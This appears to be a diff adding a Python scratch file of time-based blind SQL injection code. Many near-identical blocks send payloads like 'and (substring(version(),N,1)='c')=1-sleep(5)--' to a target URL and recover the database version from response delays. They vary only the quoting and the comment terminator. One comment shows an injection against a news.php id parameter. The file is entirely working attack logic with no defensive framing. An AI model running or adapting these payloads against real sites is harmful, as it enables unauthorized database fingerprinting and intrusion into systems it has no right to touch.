@@ -1,0 +1,349 @@
+'''
+;%00
+http://localhost/news.php?id=3
+and (substring(version(),1,1) = "5") = 1
+5.5.59
+'''
+
+########################################################################################################
+'''
+	Payload = "/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)--"
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)--"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+'''
+########################################################################################################
+
+'''
+	Payload = "/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)#"
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)#"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = "/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)/*"
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)/*"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+		
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = "'/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)"
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "'/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = "'/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)--"
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "'/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)--"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = "'/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)#"
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "'/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)#"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = "'/**/and/**/(instr(version(),'.'))/**/!=/**/'0'-sleep(5)/*"
+	if VerDone == False:
+		Version = ""
+		bVal_Getting = False
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = "/**/and/**/(substring(version()," + str(limit) + ",1)='"+VersionKeyboard[x]+"')=1-sleep(5)/*"
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = '"/**/and/**/(instr(version(),"."))/**/!=/**/"0"-sleep(5)'
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = '"/**/and/**/(substring(version(),' + str(limit) + ',1)="'+VersionKeyboard[x]+'")=1-sleep(5)'
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = '"/**/and/**/(instr(version(),"."))/**/!=/**/"0"-sleep(5)--'
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = '"/**/and/**/(substring(version(),' + str(limit) + ',1)="'+VersionKeyboard[x]+'")=1-sleep(5)--'
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+	Payload = '"/**/and/**/(instr(version(),"."))/**/!=/**/"0"-sleep(5)#'
+	if VerDone == False:
+		bVal_Getting = False
+		Version = ""
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = '"/**/and/**/(substring(version(),' + str(limit) + ',1)="'+VersionKeyboard[x]+'")=1-sleep(5)#'
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+
+########################################################################################################
+
+	Payload = '"/**/and/**/(instr(version(),"."))/**/!=/**/"0"-sleep(5)/*'
+	if VerDone == False:
+		Version = ""
+		bVal_Getting = False
+		if int(res.elapsed.total_seconds()) > int(Average):
+			print("Payload: " + Payload + " | Status: Vuln")
+			limit = 1
+			x = 0
+			while bVal_Getting == False:	
+				Payload = '"/**/and/**/(substring(version(),' + str(limit) + ',1)="'+VersionKeyboard[x]+'")=1-sleep(5)/*'
+				if x == len(VersionKeyboard):
+					print("all version info")
+					VerDone = True
+					bVal_Getting = True
+				elif Version == "0000":
+					print("It is false postive")
+					bVal_Getting = True			
+				else:
+					res = requests.get(website +  Payload)
+	
+					if int(res.elapsed.total_seconds()) > int(Average):
+						Version += VersionKeyboard[x]
+						print("Payload: " + Payload + " | Version: " + Version)
+						limit += 1
+						x = -1
+				x += 1
+		else:
+			print("Payload: " + Payload + " | Status: Not vuln")
+			VerDone = True	
+'''
